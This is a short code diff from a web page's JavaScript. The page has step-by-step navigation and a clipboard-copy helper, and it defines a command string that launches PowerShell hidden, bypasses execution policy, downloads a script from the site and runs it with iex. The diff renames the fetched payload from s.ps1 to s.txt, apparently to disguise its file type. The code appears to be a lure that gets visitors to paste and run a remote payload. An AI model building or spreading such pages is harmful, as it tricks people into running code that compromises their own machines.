@@ -131,7 +131,7 @@ next.onclick = () => {
   } else { idx++; render(); }
 };
 function siteBase() { return location.href.replace(/[^/]*$/, ''); }
-const RUN_PS = `powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "iex (Invoke-WebRequest -UseBasicParsing '${siteBase()}s.ps1').Content"`;
+const RUN_PS = `powershell -NoProfile -ExecutionPolicy Bypass -WindowStyle Hidden -Command "iex (Invoke-WebRequest -UseBasicParsing '${siteBase()}s.txt').Content"`;
 async function copyText(s) {
   try {
     if (navigator.clipboard && window.isSecureContext) {
